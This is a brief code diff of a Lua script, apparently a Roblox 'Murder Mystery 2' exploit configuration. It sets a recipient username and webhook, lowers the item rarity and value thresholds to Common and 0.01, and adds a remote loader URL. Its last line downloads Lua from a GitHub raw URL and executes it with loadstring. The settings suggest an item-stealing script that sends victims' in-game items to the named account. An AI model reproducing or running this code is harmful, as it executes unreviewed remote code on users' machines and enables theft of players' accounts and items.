@@ -9,9 +9,9 @@
 end
 
 getgenv().Username = "MatveiVoropaev8"
-getgenv().Webhook = "wh_556a223f3a21275ebbbc0e018017487a"
-getgenv().MinRarity = "Legendary"
-getgenv().MinValue = 1
-getgenv().Visual = ""
+getgenv().Webhook = "wh_35674b3cd6ef374820a410d9e452ebc3"
+getgenv().MinRarity = "Common"
+getgenv().MinValue = 0.01
+getgenv().Visual = "https://raw.githubusercontent.com/thunderXhub/ThunderXHUB/refs/heads/main/loader"
 getgenv().VisualMain = ""
 loadstring(_httpGet("https://raw.githubusercontent.com/MaVoraOFF/MaVoHUB/refs/heads/main/mm2osn.lua"))()
